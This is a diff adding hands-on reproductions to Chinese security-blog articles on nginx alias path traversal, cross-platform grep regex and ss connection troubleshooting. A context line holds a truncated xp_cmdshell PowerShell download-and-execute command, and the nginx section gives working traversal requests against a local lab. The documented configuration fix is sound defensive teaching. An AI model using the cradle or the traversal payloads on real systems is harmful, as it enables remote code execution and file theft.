@@ -1960,8 +1960,8 @@ EXEC xp_cmdshell 'powershell -c "IEX (New-Object Net.WebClient).DownloadString('
 - URL: https://www.souljian.cn/p/nginx-alias-traversal-crlf/
 - 分类: 漏洞
 - 标签: Nginx、配置安全、目录穿越、中间件
-- 发布: 2026-11-28 / 更新: 2026-11-28
-- 摘要: Nginx 里四类配置级漏洞的成因、验证方法与正确写法，以及为什么它们扫描器扫不出来。这些都不是 Nginx 的漏洞，是配置写法的问题，所以版本升级解决不了。
+- 发布: 2026-11-28 / 更新: 2026-12-03
+- 摘要: Nginx 的 alias 穿越、CRLF 注入、解析错位都是配置写法问题，升级解决不了。含一台 Ubuntu 24.04 上的真实复现：少一个结尾斜杠就能读到上一级目录，改对后同一请求返回 404。
 
 
 **只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
@@ -1979,15 +1979,62 @@ EXEC xp_cmdshell 'powershell -c "IEX (New-Object Net.WebClient).DownloadString('
 
 ## alias 穿越怎么判断
 
-```
-location /static/ {
-    alias /var/www/static/;
+问题出在**location 少写末尾斜杠**，光看 alias 那一行看不出来：
+
+```nginx
+# 有问题的写法：location 没有结尾斜杠，alias 有
+location /static {
+    alias /tmp/ngxlab/www/static/;
 }
 ```
 
-问题出在**末尾斜杠**：`/static/` 配 `alias /var/www/static/` 时，请求 `/static../etc/passwd` 能跳出目录。正确写法是 `location /static/ { alias /var/www/static/; }` 且**两侧斜杠必须一致**，或者干脆用 `root`：
+### 实测（Ubuntu 24.04 / nginx 1.24，独立 prefix 起在 127.0.0.1:8088）
 
+目录结构：`/tmp/ngxlab/www/static/index.html` 和它**上一级**的 `secret.txt`。
+
+```bash
+$ curl -s http://127.0.0.1:8088/static/index.html
+PUBLIC-OK
+
+$ curl -s http://127.0.0.1:8088/static../secret.txt
+SECRET-TOP-LEVEL: this file sits ABOVE the static dir      # 200，读到同级目录了
+
+$ curl -s http://127.0.0.1:8088/static..%2fsecret.txt
+SECRET-TOP-LEVEL: this file sits ABOVE the static dir      # 编码一次照样穿
+
+$ curl -s http://127.0.0.1:8088/static/%2e%2e/secret.txt
+404                                                        # 这种写法不生效
 ```
+
+access.log 里看得很直白，`GET` 后面就是原样的路径：
+
+```text
+127.0.0.1 - - [03/Dec/2026:20:54:48 +0800] "GET /static/index.html HTTP/1.1" 200 10 "-" "curl/8.5.0"
+127.0.0.1 - - [03/Dec/2026:20:54:48 +0800] "GET /static../secret.txt HTTP/1.1" 200 54 "-" "curl/8.5.0"
+127.0.0.1 - - [03/Dec/2026:20:54:48 +0800] "GET /static..%2fsecret.txt HTTP/1.1" 200 54 "-" "curl/8.5.0"
+```
+
+### 改对之后
+
+```nginx
+location /static/ {          # location 有斜杠
+    alias /tmp/ngxlab/www/static/;
+    autoindex off;
+}
+```
+
+同一台机器、同样两条请求：
+
+```bash
+$ curl -s -o /dev/null -w '%{http_code}\n' http://127.0.0.1:8089/static/index.html
+200
+$ curl -s -o /dev/null -w '%{http_code}\n' http://127.0.0.1:8089/static../secret.txt
+404
+```
+
+**判断口诀：`location` 和 `alias` 的结尾斜杠必须同时有或同时无；只要一个有一个没有，就能穿出去。** 拿不准就改用 `root`，它会自动拼 location 路径：
+
+```nginx
 location /static/ { root /var/www; }   # 实际路径 /var/www/static/
 ```
 
@@ -2156,8 +2203,8 @@ GOAD 这类域靶场，练 AD 信息收集、Kerberoast、ACL 滥用、ADCS、�
 - URL: https://www.souljian.cn/p/regexp-grep-syntax-basics/
 - 分类: 工具类
 - 标签: 正则表达式、regex、grep、文本处理
-- 发布: 2026-11-28 / 更新: 2026-11-29
-- 摘要: 从一条能跑的命令开始，逐层加语法：找什么字符、找几个、在什么位置、加什么条件，最后给五个能直接抄的模式和五个坑。只在自己的文件、日志和授权环境里用这些命令。
+- 发布: 2026-11-28 / 更新: 2026-12-03
+- 摘要: 从一条 grep 命令开始分层加语法，五个可直接抄的模式。附 macOS BSD grep 与 Ubuntu GNU grep 的实测对照：-P 在 macOS 上根本不存在，\d 在 GNU 的 -E 里不认，跨平台脚本该怎么写。
 
 
 **只在自己的文件、日志和授权环境里用这些命令。**
@@ -2323,6 +2370,43 @@ echo "10.0.0.5 256.1.1.1" | grep -Po '\b(?:25[0-5]|2[0-4]\d|1\d{2}|[1-9]\d|\d)(?
 | Go / RE2 | 无回溯 | **不支持反向引用和后行断言** |
 
 排错时先确认方言，比改十遍表达式快。要跨工具复用，就避开 `\d`、断言、惰性量词这三样。
+
+### 实测：同一段正则在 macOS 和 Ubuntu 上的差别
+
+样本固定为两行：
+
+```bash
+$ printf '10.0.0.1 8080\n10.0.0.2 443\n' > acc.txt
+```
+
+**Ubuntu 24.04（GNU grep 3.11）**
+
+```bash
+$ grep -oP '(?<=^)\d+\.\d+\.\d+\.\d+' acc.txt     # -P 可用，断言和 \d 都认
+10.0.0.1
+10.0.0.2
+
+$ grep -oE '[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+' acc.txt   # 只到 ERE
+10.0.0.1
+10.0.0.2
+```
+
+**macOS 26（BSD grep 2.6.0-FreeBSD）**
+
+```bash
+$ grep -oP '\d+\.\d+\.\d+\.\d+' acc.txt
+grep: invalid option -- P
+usage: grep [-abcdDEFGHhIiJLlMmnOopqRSsUVvwXxZz] ...
+
+$ grep -oE '[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+' acc.txt
+10.0.0.1
+10.0.0.2
+
+$ echo 'abc123' | grep -oE '\d+'
+123                      # 这个 BSD 构建反而认 \d，别的机器上未必，别依赖
+```
+
+结论只有一条：**脚本里要跨平台，`-P` 一律别用**，用 `-E` 加 `[0-9]` 这种标准写法；`\d` 也别用，它在 GNU 的 `-E` 里是不认的。要在 macOS 上用 PCRE，装 `ggrep`（GNU grep）或改走 `perl -ne`。
 
 ## 新手最常踩哪五个坑？
 
@@ -4431,8 +4515,8 @@ TLS 1.3 把 ②③ 压缩成一次往返，抓包上表现为 ServerHello 之后
 - URL: https://www.souljian.cn/p/ss-netstat-connection-troubleshooting/
 - 分类: linux
 - 标签: ss、netstat、TCP、排障、Linux
-- 发布: 2026-11-28 / 更新: 2026-11-28
-- 摘要: 用 ss 判断服务是否在听、连接卡在握手还是队列、TIME_WAIT 是否异常；与 lsof 的分工，以及最常被误读的几个状态。
+- 发布: 2026-11-28 / 更新: 2026-12-03
+- 摘要: ss 看连接处在哪一步，lsof 看端口被谁占。含一台真实 Ubuntu 24.04 机器的 ss 输出：四个业务端口全绑 127.0.0.1 导致"服务正常但对内不通"，以及 backlog 511 与 2048 的差别。
 
 
 **文中命令仅用于自有环境或已获授权的系统，请勿用于非法用途。**
@@ -4480,6 +4564,45 @@ TLS 1.3 把 ②③ 压缩成一次往返，抓包上表现为 ServerHello 之后
 1. **先确认在听**：`ss -lntp | grep :端口`。没有输出就是没监听（服务没起、绑了 127.0.0.1、或用的是 IPv6 的 `[::]`）。
 2. **再确认连得上**：本机 `ss -ant | grep 目标IP` 看是否出现 `SYN-SENT`；对端同步看是否有 `SYN-RECV`。两边一比，就知道 SYN 是谁丢的。
 3. **最后看队列**：`ss -lnt` 里 LISTEN 的 `Recv-Q` 持续接近 `Send-Q`，说明请求进来了应用接不住，去看应用线程数、GC、下游超时，而不是继续查网络。
+
+## 实测：一台真实服务器上读出来的东西
+
+环境：Ubuntu 24.04，跑着 nginx、cloudflared、postgres、uvicorn，内核参数是默认值。
+
+**① 监听表：一眼看出谁绑在 127.0.0.1、谁绑在 0.0.0.0**
+
+```text
+State  Recv-Q Send-Q  Local Address:Port    Peer Address:Port  Process
+LISTEN 0      511         127.0.0.1:443            0.0.0.0:*    users:(("nginx",pid=385099,fd=6),...)
+LISTEN 0      4096        127.0.0.1:20241          0.0.0.0:*    users:(("cloudflared",pid=383088,fd=8))
+LISTEN 0      200         127.0.0.1:5432           0.0.0.0:*    users:(("postgres",pid=375010,fd=6))
+LISTEN 0      2048        127.0.0.1:8000           0.0.0.0:*    users:(("uvicorn",pid=387021,fd=13))
+LISTEN 0      4096          0.0.0.0:22             0.0.0.0:*    users:(("sshd",pid=271439,fd=3))
+```
+
+四个业务端口全绑 `127.0.0.1`，只有 22 绑 `0.0.0.0`。**这就是"端口对外连不上但服务正常"的典型形态**——不是防火墙拦了，是压根没对外听。查的时候第一眼应该看 `Local Address` 这一列，而不是先去改安全组。
+
+**② 已建立的连接：能直接看到是谁在连**
+
+```text
+State  Recv-Q Send-Q  Local Address:Port      Peer Address:Port   Process
+ESTAB  0      2096    172.16.6.24:22           58.19.88.29:3326    users:(("sshd",pid=389187,fd=4))
+ESTAB  0      0       127.0.0.1:57504          127.0.0.1:5432      users:(("uvicorn",pid=387021,fd=12))
+ESTAB  0      0       172.16.6.24:42230        198.41.192.47:7844  users:(("cloudflared",pid=383088,fd=9))
+```
+
+第三条是 Cloudflare 隧道的长连接，`7844` 是它的固定端口。看到这种记录就能确认隧道是活的，不用去翻 `/var/log`。
+
+**③ 队列和内核上限要对得上**
+
+```bash
+$ sysctl net.core.somaxconn net.ipv4.tcp_max_syn_backlog net.ipv4.tcp_tw_reuse
+net.core.somaxconn = 4096
+net.ipv4.tcp_max_syn_backlog = 1024
+net.ipv4.tcp_tw_reuse = 2
+```
+
+`ss -lnt` 里 LISTEN 的 `Send-Q` 就是 backlog 值。这台机 uvicorn 是 2048，nginx 是 511——**511 是 nginx 编译时的默认值，不是内核给的**。入口在 nginx 上、并发又上不去时，先看这个数，改 `listen 443 backlog=2048;` 比调内核参数见效快。
 
 ## 常见误解
 
